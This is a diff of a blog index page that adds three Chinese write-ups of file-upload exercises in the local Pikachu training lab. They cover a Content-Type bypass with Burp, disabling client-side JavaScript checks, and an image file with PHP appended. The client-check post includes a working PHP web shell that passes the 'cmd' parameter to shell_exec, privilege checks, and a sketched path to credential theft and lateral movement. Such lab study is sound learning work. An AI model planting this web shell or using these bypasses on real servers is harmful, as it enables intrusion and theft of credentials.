+        <h2 id="1-建立基线，没提交文件之前"><a href="#1-建立基线，没提交文件之前" class="headerlink" title="1. 建立基线，没提交文件之前"></a>1. 建立基线，没提交文件之前</h2><p>打开 F12：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/01.png" class="">
+<p><em>图 1　还没提交表单时的请求</em></p>
+<p><code>Request method</code> &#x3D; <code>GET</code>，还没有提交表单。</p>
+<h2 id="2-直接上传一个无害的-php-脚本试探-——-探针脚本"><a href="#2-直接上传一个无害的-php-脚本试探-——-探针脚本" class="headerlink" title="2. 直接上传一个无害的 php 脚本试探 —— 探针脚本"></a>2. 直接上传一个无害的 php 脚本试探 —— 探针脚本</h2><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/02.png" class="">
+<p><em>图 2　上传探针脚本</em></p>
+<p>点击 F12 中的 <code>servercheck.php</code>：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/03.png" class="">
+<p><em>图 3　探针被拒绝，但请求确实发出去了</em></p>
+<p>php 脚本不能被服务器执行，同时 <code>Request method</code> &#x3D; <code>POST</code>，说明请求传到了服务器，是服务器在检查文件 —— 那么服务器是怎么检查文件的？</p>
+<h2 id="3-用-Burp-拦截请求，判断服务器检查文件的方式"><a href="#3-用-Burp-拦截请求，判断服务器检查文件的方式" class="headerlink" title="3. 用 Burp 拦截请求，判断服务器检查文件的方式"></a>3. 用 Burp 拦截请求，判断服务器检查文件的方式</h2><p>服务器检查文件时可以看到：文件名，类型声明，文件内容本身，文件大小。</p>
+<p>用 Burp 拦截请求后，<strong>控制单一变量</strong>。</p>
+<h3 id="3-1-打开-Burp，进到靶场页面"><a href="#3-1-打开-Burp，进到靶场页面" class="headerlink" title="3.1 打开 Burp，进到靶场页面"></a>3.1 打开 Burp，进到靶场页面</h3><p>点击 Proxy 中的 Open browser，在网页中输入：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/servercheck.php</span><br></pre></td></tr></table></figure>
+
+<h3 id="3-2-抓包并送进-Repeater"><a href="#3-2-抓包并送进-Repeater" class="headerlink" title="3.2 抓包并送进 Repeater"></a>3.2 抓包并送进 Repeater</h3><p>在该网页中上传探针文件，Proxy → HTTP history 中抓到了那条 POST 的请求，右键 → Send to Repeater。</p>
+<p>Repeater 的用法是「抓一次包，之后随便改、反复发」，正好用来做控制单一变量的实验设计。</p>
+<p>进 Repeater 后依次做三组：</p>
+<p><strong>第一组：建立基线</strong>，直接 Send，Response 中搜索 <code>notice</code>：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/04.png" class="">
+<p><em>图 4　基线的响应</em></p>
+<p><strong>第二组：只改文件名（后缀）：</strong></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/05.png" class="">
+<p><em>图 5　只改后缀</em></p>
+<p><strong>第三组：只改类型声明：</strong></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/06.png" class="">
+<p><em>图 6　只改 Content-Type</em></p>
+<h3 id="3-3-三组结果对照"><a href="#3-3-三组结果对照" class="headerlink" title="3.3 三组结果对照"></a>3.3 三组结果对照</h3><p>三组实验后，只剩下了 <code>probe_b.php</code> 文件：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/07.png" class="">
+<p><em>图 7　uploads 目录里只剩一个文件</em></p>
+<p>另外两个文件（<code>Content-Type: application/octet-stream</code>）都被丢掉了，只剩下第三个（<code>Content-Type</code> 改成了 <code>image/jpeg</code>）。</p>
+<p><strong>&#x3D;&#x3D;》服务器只看客户端 POST 文件的 <code>Content-Type</code>。</strong></p>
+<p>验证：访问</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/probe_b.php</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/08.png" class="">
+<p><em>图 8　文件能访问，但代码没被执行</em></p>
+<h2 id="4-分析源码"><a href="#4-分析源码" class="headerlink" title="4. 分析源码"></a>4. 分析源码</h2><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/09.png" class="">
+<p><em>图 9　服务端只判断文件类型</em></p>
+<p>服务器只对文件的类型做判断。</p>
+<h2 id="5-总结"><a href="#5-总结" class="headerlink" title="5. 总结"></a>5. 总结</h2><p>漏洞仍然是「任意文件上传」（服务端零校验 + 原名落地 + 目录可访问），只是多了一道检查：文件类型。</p>
+<blockquote>
+<p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
+</blockquote>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-servercheck/" data-id="cuiduvDsrvQbSMeok9hPfSwTm" data-title="Pikachu 不安全文件上传（server check）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Burp-Repeater/" rel="tag">Burp Repeater</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Content-Type/" rel="tag">Content-Type</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-Pikachu-不安全文件上传-clientcheck" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T21:10:00.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">不安全文件上传</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/">Pikachu 不安全文件上传（client check）</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h2 id="1-建立基线，正常传照片"><a href="#1-建立基线，正常传照片" class="headerlink" title="1. 建立基线，正常传照片"></a>1. 建立基线，正常传照片</h2><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/01.png" class="">
+<p><em>图 1　正常上传一张图片</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/02.png" class="">
+<p><em>图 2　上传成功的回显</em></p>
+<h2 id="2-写脚本，并上传无害脚本"><a href="#2-写脚本，并上传无害脚本" class="headerlink" title="2. 写脚本，并上传无害脚本"></a>2. 写脚本，并上传无害脚本</h2><p>打开记事本，改后缀为 php：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="title function_ invoke__">phpinfo</span>();</span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/03.png" class="">
+<p><em>图 3　尝试上传 shell.php</em></p>
+<p>同时在 Network 里没有新增 <code>clientcheck.php</code> 的 POST —— 浏览器 JS 自己拦的（前端校验），文件并没有发到服务器。</p>
+<p>所以思路是：绕过前端校验 → 禁用前端 JavaScript，再传一次。</p>
+<h2 id="3-禁用-JavaScript，再传一次"><a href="#3-禁用-JavaScript，再传一次" class="headerlink" title="3. 禁用 JavaScript，再传一次"></a>3. 禁用 JavaScript，再传一次</h2><p>在 F12 中按 <code>Ctrl + Shift + P</code>，输入 JavaScript，点击「禁用 JavaScript」，不要关 F12，回到页面，再选 <code>shell.php</code> 上传。</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/04.png" class="">
+<p><em>图 4　禁用 JS 后上传</em></p>
+<p>文件上传成功。</p>
+<h2 id="4-访问传上去的文件"><a href="#4-访问传上去的文件" class="headerlink" title="4. 访问传上去的文件"></a>4. 访问传上去的文件</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/shell.php</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/05.png" class="">
+<p><em>图 5　phpinfo 被服务器执行</em></p>
+<p>文件上传成功，而且 PHP 代码被服务器执行了。</p>
+<h2 id="5-验证命令可执行"><a href="#5-验证命令可执行" class="headerlink" title="5. 验证命令可执行"></a>5. 验证命令可执行</h2><p>把 <code>shell.php</code> 内容改成：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="variable">$o</span> = <span class="title function_ invoke__">shell_exec</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;cmd&#x27;</span>]);</span><br><span class="line"><span class="keyword">echo</span> <span class="string">&#x27;&lt;pre&gt;&#x27;</span>;</span><br><span class="line"><span class="keyword">echo</span> <span class="title function_ invoke__">iconv</span>(<span class="string">&#x27;GBK&#x27;</span>, <span class="string">&#x27;UTF-8//IGNORE&#x27;</span>, <span class="variable">$o</span>);</span><br><span class="line"><span class="keyword">echo</span> <span class="string">&#x27;&lt;/pre&gt;&#x27;</span>;</span><br><span class="line"><span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>把从网址拿到的命令参数 <code>?cmd=xxx</code> 交给 <code>shell_exec()</code>（Windows 执行后输出为字符串），再把命令输出中的 GBK 编码转成 UTF-8，最后显示到网页上。</p>
+<p>重新上传覆盖，然后访问：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/shell.php?cmd=whoami</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/06.png" class="">
+<p><em>图 6　whoami 输出</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/07.png" class="">
+<p><em>图 7　命令执行结果</em></p>
+<p><strong>&#x3D;》任意命令执行成立。</strong></p>
+<h2 id="6-探测这个-shell-的执行能力"><a href="#6-探测这个-shell-的执行能力" class="headerlink" title="6. 探测这个 shell 的执行能力"></a>6. 探测这个 shell 的执行能力</h2><p>按能力维度逐项验证：身份 → 权限 → 网络 → 文件系统边界 → 敏感配置 → 进程。</p>
+<p>在地址栏改 <code>cmd=</code> 后面的内容，但注意 URL 里的特殊字符要编码。</p>
+<p><strong>确认拿到的权限：</strong></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/shell.php?cmd=whoami+/priv</span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/08.png" class="">
+<p><em>图 8　当前账号持有的特权</em></p>
+<p><code>SeDebugPrivilege</code>（调试程序）允许持有者打开任意进程的完整句柄、读写其内存，是本机权限的根节点。<code>SeImpersonatePrivilege</code>（模拟客户端）则默认也授予管理员及多数服务账户，为低权限服务账户提供通往 SYSTEM 的通道。</p>
+<p>所以这个上传洞的真实危害不是「能执行命令」，而是：</p>
+<blockquote>
+<p>上传一个文件 → 命令执行 → 继承管理员令牌 → 读取凭据 → 用凭据横向打内网其他机器。</p>
+</blockquote>
+<h2 id="7-分析源码"><a href="#7-分析源码" class="headerlink" title="7. 分析源码"></a>7. 分析源码</h2><table>
+<thead>
+<tr>
+<th>语言</th>
+<th>在文件里的样子</th>
+<th>谁执行</th>
+<th>攻击者能不能改</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>PHP</td>
+<td><code>&lt;?php</code> 和 <code>?&gt;</code> 之间的所有东西</td>
+<td>服务器</td>
+<td>不能，看不到源代码</td>
+</tr>
+<tr>
+<td>HTML</td>
+<td>尖括号 <code>&lt;div&gt;</code>、<code>&lt;form&gt;</code>、<code>&lt;input&gt;</code> 这些</td>
+<td>浏览器</td>
+<td>能（保存下来随便改）</td>
+</tr>
+<tr>
+<td>JavaScript</td>
+<td><code>&lt;script&gt;</code> 和 <code>&lt;/script&gt;</code> 之间的东西</td>
+<td>浏览器</td>
+<td>能，而且能直接关掉</td>
+</tr>
+</tbody></table>
+<p>这就解释了上一步为什么禁掉 JS 就能过：校验代码跑在攻击者自己的浏览器里。</p>
+<h3 id="7-1-白名单校验在前端"><a href="#7-1-白名单校验在前端" class="headerlink" title="7.1 白名单校验在前端"></a>7.1 白名单校验在前端</h3><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/09.png" class="">
+<p><em>图 9　白名单写在前端 JS 里</em></p>
+<h3 id="7-2-校验绑在「选文件」函数上"><a href="#7-2-校验绑在「选文件」函数上" class="headerlink" title="7.2 校验绑在「选文件」函数上"></a>7.2 校验绑在「选文件」函数上</h3><p>当用户点击前端的「选择文件」才开始触发检查，而攻击者可以绕过这个检查——比如用 Burp 发出去一个完整的 HTTP POST 请求，根本不会触发这个检查；或者把这个前端网页的检查属性删掉。就算检查不通过，也只是弹窗（alert）和刷新（reload），不 <code>return false</code>。</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/10.png" class="">
+<p><em>图 10　校验函数</em></p>
+<h3 id="7-3-后端是零校验"><a href="#7-3-后端是零校验" class="headerlink" title="7.3 后端是零校验"></a>7.3 后端是零校验</h3><p>调用的是零校验函数，后台并没有对上传的文件的类型、后缀名、大小进行检查。</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/11.png" class="">
+<p><em>图 11　后端未做任何检查</em></p>
+<h3 id="7-4-把真实路径回显在前端"><a href="#7-4-把真实路径回显在前端" class="headerlink" title="7.4 把真实路径回显在前端"></a>7.4 把真实路径回显在前端</h3><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/12.png" class="">
+<p><em>图 12　上传后直接给出文件路径</em></p>
+<blockquote>
+<p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
+</blockquote>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-clientcheck/" data-id="cuidtudzclH9f95eFQOH8tGXt" data-title="Pikachu 不安全文件上传（client check）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E5%89%8D%E7%AB%AF%E6%A0%A1%E9%AA%8C/" rel="tag">前端校验</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" rel="tag">命令执行</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-Pikachu-不安全文件上传-getimagesize" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T21:00:00.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/">网络渗透</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/">Pikachu实验</a>►<a class="article-category-link" href="/categories/%E7%BD%91%E7%BB%9C%E6%B8%97%E9%80%8F/Pikachu%E5%AE%9E%E9%AA%8C/%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">不安全文件上传</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/">Pikachu 不安全文件上传（getimagesize）</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h2 id="1-上传正常-jpg-图片"><a href="#1-上传正常-jpg-图片" class="headerlink" title="1. 上传正常 jpg 图片"></a>1. 上传正常 jpg 图片</h2><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/01.png" class="">
+<p><em>图 1　选一张正常的 jpg</em></p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/02.png" class="">
+<p><em>图 2　上传后的回显</em></p>
+<p>显示文件路径，但文件名是随机串且后缀强制为 jpg，<code>/uploads</code> 中有新增文件，说明成功发送到服务器了。</p>
+<h2 id="2-写探针文件试探"><a href="#2-写探针文件试探" class="headerlink" title="2. 写探针文件试探"></a>2. 写探针文件试探</h2><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> <span class="keyword">echo</span> <span class="string">&quot;PROBE_OK&quot;</span>; <span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/03.png" class="">
+<p><em>图 3　探针被拒绝</em></p>
+<p>服务器检查文件，检查文件的后缀名。</p>
+<h2 id="3-判断服务器的检查方式"><a href="#3-判断服务器的检查方式" class="headerlink" title="3. 判断服务器的检查方式"></a>3. 判断服务器的检查方式</h2><p>服务器检查文件时可以看到：文件名，类型声明，文件内容本身，文件大小。</p>
+<p><strong>只改类型声明</strong>：文件名 <code>probe.jpg</code>，Burp 中只改 <code>Content-Type</code>：<code>application/octet-stream</code> → <code>image/jpeg</code>。</p>
+<blockquote>
+<p><code>/uploads</code> 中无新增文件。</p>
+</blockquote>
+<p><strong>只改文件内容</strong>：文件名 <code>probe.jpg</code>，文件类型浏览器自动识别为 <code>image/jpeg</code>，内容是纯 PHP 代码的字符，而不是图片 jpg 标志文件头（<code>FF D8 FF E0</code>）。</p>
+<h3 id="3-1-造文件"><a href="#3-1-造文件" class="headerlink" title="3.1 造文件"></a>3.1 造文件</h3><p>记事本新建，写这一行：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> <span class="keyword">echo</span> <span class="string">&quot;PROBE_OK&quot;</span>; <span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>文件名写 <code>probe.jpg</code>（带引号写 <code>&quot;probe.jpg&quot;</code>），保存类型选「所有文件」，编码选 ANSI。</p>
+<h3 id="3-2-上传"><a href="#3-2-上传" class="headerlink" title="3.2 上传"></a>3.2 上传</h3><img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/04.png" class="">
+<p><em>图 4　上传纯 PHP 内容的 probe.jpg</em></p>
+<p><code>/uploads</code> 中无新增文件，上传不成功。</p>
+<h3 id="3-3-只改大小"><a href="#3-3-只改大小" class="headerlink" title="3.3 只改大小"></a>3.3 只改大小</h3><p>用手机拍的照片（11.4 MB，11,959,348 字节）：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/05.png" class="">
+<p><em>图 5　上传一张 11 MB 的大图</em></p>
+<p><code>/uploads</code> 中无新增文件，上传不成功。</p>
+<h3 id="3-4-把-PHP-代码拼接到真正的图片中"><a href="#3-4-把-PHP-代码拼接到真正的图片中" class="headerlink" title="3.4 把 PHP 代码拼接到真正的图片中"></a>3.4 把 PHP 代码拼接到真正的图片中</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">out.jpg 的字节 = real.jpg 的全部字节 + probe.php 的全部字节</span><br></pre></td></tr></table></figure>
+
+<p>把 <code>real.jpg</code>、<code>probe.php</code> 放在同一个文件夹，进那个文件夹，点最上面的地址栏 → 输入 <code>cmd</code> → 回车 → 执行：</p>
+<figure class="highlight bat"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">copy</span> /b real.jpg + probe.php out.jpg</span><br></pre></td></tr></table></figure>
+
+<p><code>/b</code> 是 binary 模式，按字节拼接，不做文本换行转换——否则图片头会被人为改动。</p>
+<p>记事本打开，查看最后一行：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/06.png" class="">
+<p><em>图 6　图尾多出了 PHP 代码</em></p>
+<p>上传：</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/07.png" class="">
+<p><em>图 7　图片马上传成功</em></p>
+<p>上传成功。</p>
+<h3 id="3-5-访问"><a href="#3-5-访问" class="headerlink" title="3.5 访问"></a>3.5 访问</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1/pikachu/vul/unsafeupload/uploads/2026/12/05/2468336b13b6793c0d2977371608.jpg</span><br></pre></td></tr></table></figure>
+
+<p>正常显示图片。<code>.jpg</code> 结尾的文件，服务器不会把它交给 PHP，服务器并没有执行 PHP 代码。</p>
+<h3 id="3-6-具体分析：两道限制"><a href="#3-6-具体分析：两道限制" class="headerlink" title="3.6 具体分析：两道限制"></a>3.6 具体分析：两道限制</h3><p><strong>① 命名权</strong>：<code>uploadfunction.php:157</code> 用 <code>uniqid()</code> 加强制沿用合法后缀，上传的文件落地后名字是一串随机串 + <code>.jpg</code>，攻击者控制不了最终文件名。</p>
+<p><strong>② 执行权分流</strong>：nginx 的 <code>location ~ \.php$</code>，只有 <code>.php</code> 结尾的请求会被交给 php-cgi，其余请求原样返回字节。</p>
+<p>① 让 ② 无法被利用。</p>
+<img src="/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/08.png" class="">
+<p><em>图 8　随机文件名 + 强制 .jpg 后缀</em></p>
+<h2 id="4-总结"><a href="#4-总结" class="headerlink" title="4. 总结"></a>4. 总结</h2><p>第三关通过后缀白名单、MIME、<code>getimagesize</code>、大小限制四层校验，可被「图片马」全部绕过，说明内容校验不构成有效防线；但服务器以 <code>uniqid()</code> 随机重命名且强制保留图片后缀，使文件无法被 nginx 交给 PHP 解析，上传链路在此终止。</p>
+<blockquote>
+<p>本文实验仅在自己的本地 Pikachu 靶场中进行。</p>
+</blockquote>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://shu278.github.io/2026/12/05/Pikachu-%E4%B8%8D%E5%AE%89%E5%85%A8%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0-getimagesize/" data-id="cuidKcm5hvW0G9zU6dYK-d68U" data-title="Pikachu 不安全文件上传（getimagesize）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/getimagesize/" rel="tag">getimagesize</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E5%9B%BE%E7%89%87%E9%A9%AC/" rel="tag">图片马</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
     <article id="post-hello-world" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
-    <a href="/2026/12/03/hello-world/" class="article-date">
-  <time class="dt-published" datetime="2026-12-03T14:54:31.475Z" itemprop="datePublished">2026-12-03</time>
+    <a href="/2026/12/05/hello-world/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T14:19:10.340Z" itemprop="datePublished">2026-12-05</time>
 </a>
     
   <div class="article-category">
@@ -92,7 +737,7 @@
         
   
     <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/12/03/hello-world/">Hello World</a>
+      <a class="p-name article-title" href="/2026/12/05/hello-world/">Hello World</a>
     </h1>
   
 
@@ -117,7 +762,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://shu278.github.io/2026/12/03/hello-world/" data-id="cuidGmmbI4h0M65KvOqDFqLhr" data-title="Hello World" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://shu278.github.io/2026/12/05/hello-world/" data-id="cuidXVl63Wa0aY_hs41T4nYVY" data-title="Hello World" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -166,7 +811,7 @@
       
     </div>
     <footer class="article-footer">
